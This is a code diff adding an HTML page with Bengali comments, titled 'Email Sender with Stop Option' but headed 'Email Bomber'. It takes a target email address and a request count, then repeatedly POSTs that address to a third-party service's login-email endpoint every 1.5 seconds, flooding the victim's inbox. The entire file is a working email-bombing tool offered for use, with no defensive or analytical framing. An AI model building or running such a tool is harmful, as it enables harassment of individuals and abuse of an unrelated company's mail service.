@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Email Sender with Stop Option</title>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #f0f2f5; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { background: white; padding: 25px; border-radius: 15px; box-shadow: 0 10px 30px rgba(0,0,0,0.1); width: 100%; max-width: 380px; text-align: center; }
+        h2 { color: #333; margin-bottom: 20px; }
+        input { width: 100%; padding: 12px; margin-bottom: 15px; border: 1px solid #ddd; border-radius: 8px; box-sizing: border-box; }
+        .btn-group { display: flex; gap: 10px; }
+        button { flex: 1; padding: 12px; border: none; border-radius: 8px; font-weight: bold; cursor: pointer; transition: 0.3s; }
+        #startBtn { background-color: #007bff; color: white; }
+        #startBtn:disabled { background-color: #ccc; }
+        #stopBtn { background-color: #dc3545; color: white; display: none; } /* শুরুতে হাইড থাকবে */
+        #status { margin-top: 20px; padding: 10px; border-radius: 8px; background: #f8f9fa; font-size: 13px; max-height: 200px; overflow-y: auto; border: 1px solid #eee; text-align: left; }
+        .log-entry { padding: 5px; border-bottom: 1px solid #eee; }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <h2>Email Bomber</h2>
+    <input type="email" id="targetEmail" placeholder="Enter Email Address">
+    <input type="number" id="reqCount" placeholder="Number of Requests">
+    
+    <div class="btn-group">
+        <button id="startBtn" onclick="startProcess()">Start Sending</button>
+        <button id="stopBtn" onclick="stopProcess()">Stop Now</button>
+    </div>
+
+    <div id="status">Ready to send...</div>
+</div>
+
+<script>
+    let isRunning = false; // কন্ট্রোল ভেরিয়েবল
+
+    async function startProcess() {
+        const email = document.getElementById('targetEmail').value;
+        const count = document.getElementById('reqCount').value;
+        const statusDiv = document.getElementById('status');
+        const startBtn = document.getElementById('startBtn');
+        const stopBtn = document.getElementById('stopBtn');
+
+        if (!email || !count) {
+            alert("সবগুলো ঘর পূরণ করুন!");
+            return;
+        }
+
+        // সেটআপ
+        isRunning = true;
+        startBtn.disabled = true;
+        stopBtn.style.display = "block"; // স্টপ বাটন দেখাবে
+        statusDiv.innerHTML = "<b>Starting...</b><br>";
+
+        const url = "https://api.pokepay.cc/home/index/emailSend";
+
+        for (let i = 1; i <= count; i++) {
+            // চেক করা হবে ইউজার স্টপ বাটন টিপেছে কি না
+            if (!isRunning) {
+                const entry = document.createElement('div');
+                entry.style.color = "orange";
+                entry.innerHTML = "<b>Stopped by User!</b>";
+                statusDiv.prepend(entry);
+                break;
+            }
+
+            try {
+                const response = await fetch(url, {
+                    method: "POST",
+                    headers: {
+                        "Content-Type": "application/json;charset=utf-8",
+                        "platform": "H5"
+                    },
+                    body: JSON.stringify({ email: email, event: "login" })
+                });
+
+                const data = await response.json();
+                const entry = document.createElement('div');
+                entry.className = 'log-entry';
+                entry.innerText = `Attempt ${i}: ${data.errstr || "Success"}`;
+                statusDiv.prepend(entry);
+
+            } catch (error) {
+                const entry = document.createElement('div');
+                entry.className = 'log-entry';
+                entry.style.color = 'red';
+                entry.innerText = `Attempt ${i}: Failed (Check CORS)`;
+                statusDiv.prepend(entry);
+            }
+
+            // ১.৫ সেকেন্ড গ্যাপ
+            await new Promise(resolve => setTimeout(resolve, 1500));
+        }
+
+        // শেষ হলে বাটন রিসেট
+        resetButtons();
+    }
+
+    function stopProcess() {
+        isRunning = false; // লুপ থামিয়ে দেবে
+    }
+
+    function resetButtons() {
+        document.getElementById('startBtn').disabled = false;
+        document.getElementById('stopBtn').style.display = "none";
+    }
+</script>
+
+</body>
+</html>
+
